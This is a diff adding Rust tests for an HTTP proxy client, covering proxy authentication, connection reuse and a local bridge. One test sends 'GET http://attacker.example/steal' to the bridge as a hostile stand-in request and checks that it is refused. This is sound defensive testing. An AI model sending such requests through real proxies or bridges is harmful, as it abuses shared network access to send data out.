@@ -400,6 +400,123 @@ fn socks_proxy_from_settings() {
     assert_eq!(seen.lock().unwrap().len(), 1);
 }
 
+/// An HTTP proxy that answers absolute-form requests itself (as if it were
+/// the server) with `ok`, and everything else with 407. With `keep_alive` it
+/// serves further requests on a connection and ignores `Connection: close`;
+/// without, it closes after one response but does not say so in it. Records
+/// `"<request line> creds=<none|ok|bad>"`.
+fn answering_proxy(auth: &'static str, keep_alive: bool) -> (SocketAddr, Arc<Mutex<Vec<String>>>) {
+    let listener = TcpListener::bind("127.0.0.1:0").unwrap();
+    let addr = listener.local_addr().unwrap();
+    let seen = Arc::new(Mutex::new(Vec::new()));
+    let seen2 = seen.clone();
+    let want = format!("basic {}", base64::engine::general_purpose::STANDARD.encode(auth));
+    std::thread::spawn(move || {
+        for mut c in listener.incoming().flatten() {
+            let (seen, want) = (seen2.clone(), want.clone());
+            std::thread::spawn(move || loop {
+                let mut head = Vec::new();
+                let mut b = [0u8; 1];
+                while !head.ends_with(b"\r\n\r\n") {
+                    if c.read(&mut b).unwrap_or(0) == 0 {
+                        return;
+                    }
+                    head.push(b[0]);
+                }
+                let head = String::from_utf8_lossy(&head).into_owned();
+                let header = |name: &str| head.lines().find_map(|l| l.split_once(':').filter(|(n, _)| n.trim().eq_ignore_ascii_case(name)).map(|(_, v)| v.trim().to_string()));
+                let length: usize = header("content-length").and_then(|v| v.parse().ok()).unwrap_or(0);
+                let mut body = vec![0u8; length];
+                if c.read_exact(&mut body).is_err() {
+                    return;
+                }
+                let creds = match header("proxy-authorization") {
+                    None => "none",
+                    Some(v) if v.eq_ignore_ascii_case(&want) => "ok",
+                    Some(_) => "bad",
+                };
+                let line = head.lines().next().unwrap_or("").to_string();
+                seen.lock().unwrap().push(format!("{line} creds={creds}"));
+                let answer: &[u8] = if creds == "ok" && line.contains(" http://") { b"HTTP/1.1 200 OK\r\nContent-Length: 2\r\n\r\nok" } else { b"HTTP/1.1 407 Proxy Authentication Required\r\nProxy-Authenticate: Basic realm=\"t\"\r\nContent-Length: 0\r\n\r\n" };
+                if c.write_all(answer).is_err() {
+                    return;
+                }
+                if !keep_alive {
+                    let _ = c.shutdown(std::net::Shutdown::Both);
+                    return;
+                }
+            });
+        }
+    });
+    (addr, seen)
+}
+
+#[test]
+fn no_proxy_credentials_while_the_password_is_unknown() {
+    let (_g, _dir, _) = setup();
+    let (proxy_addr, seen) = answering_proxy("CORP\\alice:pw", false);
+    // Authentication with a login, but the remembered password is not loaded
+    // (or the database is locked, or it was not remembered).
+    let cfg = NetConfig { proxy: manual_proxy(proxy_addr, Some(("CORP\\alice", ""))), ..Default::default() };
+    // HTTPS: ureq's own CONNECT; plain HTTP: absolute form.
+    for url in ["https://pypi.org/simple/", "http://far.test/x"] {
+        let e = check_connection(&cfg, url).unwrap_err();
+        assert!(e.contains("no proxy password is known"), "{url}: {e}");
+    }
+    let lines = seen.lock().unwrap().clone();
+    assert_eq!(lines, vec!["CONNECT pypi.org:443 HTTP/1.1 creds=none".to_string(), "GET http://far.test/x HTTP/1.1 creds=none".to_string()], "no `login:` with an empty password");
+    // With the password, the same requests authenticate.
+    let cfg = NetConfig { proxy: manual_proxy(proxy_addr, Some(("CORP\\alice", "pw"))), ..Default::default() };
+    assert!(check_connection(&cfg, "http://far.test/x").unwrap().contains("HTTP 200"));
+    assert_eq!(seen.lock().unwrap().last().unwrap(), "GET http://far.test/x HTTP/1.1 creds=ok");
+}
+
+#[test]
+fn bridged_connections_are_not_reused_by_a_keep_alive_proxy() {
+    let (_g, _dir, _) = setup();
+    // The proxy keeps connections open although it was asked to close them.
+    let (proxy_addr, seen) = answering_proxy("me:pw", true);
+    let cfg = NetConfig { proxy: manual_proxy(proxy_addr, Some(("me", "pw"))), ..Default::default() };
+    let agent = agent_builder_with(&cfg, "http://far.test/a").timeout(Duration::from_secs(20)).build();
+    for path in ["a", "b", "c"] {
+        let resp = agent.get(&format!("http://far.test/{path}")).call().unwrap_or_else(|e| panic!("/{path}: {e}"));
+        assert_eq!(resp.into_string().unwrap(), "ok");
+    }
+    let lines = seen.lock().unwrap().clone();
+    assert_eq!(lines, ["a", "b", "c"].map(|p| format!("GET http://far.test/{p} HTTP/1.1 creds=ok")).to_vec(), "every request rewritten, with credentials");
+}
+
+#[test]
+fn bridged_posts_never_meet_a_connection_the_proxy_closed() {
+    let (_g, _dir, _) = setup();
+    // The proxy closes after each response without saying `Connection: close`.
+    let (proxy_addr, seen) = answering_proxy("me:pw", false);
+    let cfg = NetConfig { proxy: manual_proxy(proxy_addr, Some(("me", "pw"))), ..Default::default() };
+    let agent = agent_builder_with(&cfg, "http://far.test/").timeout(Duration::from_secs(20)).build();
+    for i in 0..20 {
+        let url = format!("http://far.test/{i}");
+        let resp = if i % 2 == 0 { agent.get(&url).call() } else { agent.post(&url).send_string("payload") };
+        assert_eq!(resp.unwrap_or_else(|e| panic!("request {i}: {e}")).into_string().unwrap(), "ok");
+    }
+    assert_eq!(seen.lock().unwrap().len(), 20);
+}
+
+#[test]
+fn the_bridge_forwards_no_request_for_another_host() {
+    let (_g, _dir, _) = setup();
+    let (proxy_addr, seen) = answering_proxy("me:pw", false);
+    let proxy = ProxyServer { host: "127.0.0.1".into(), port: proxy_addr.port(), user: Some("me".into()), password: Some("pw".into()) };
+    // A program that connects to the bridge before ureq does and asks for its own target.
+    let bridge = ureq::Resolver::resolve(&http_bridge::HttpProxyResolver::new(proxy), "far.test:80").unwrap()[0];
+    let mut c = TcpStream::connect(bridge).unwrap();
+    c.write_all(b"GET http://attacker.example/steal HTTP/1.1\r\nHost: attacker.example\r\n\r\n").unwrap();
+    let mut answer = Vec::new();
+    let _ = c.read_to_end(&mut answer);
+    assert!(answer.is_empty(), "{}", String::from_utf8_lossy(&answer));
+    std::thread::sleep(Duration::from_millis(100));
+    assert!(seen.lock().unwrap().is_empty(), "the proxy got {:?}", seen.lock().unwrap());
+}
+
 #[test]
 fn check_connection_reports_bad_urls_and_refused_connections() {
     let (_g, _dir, _) = setup();
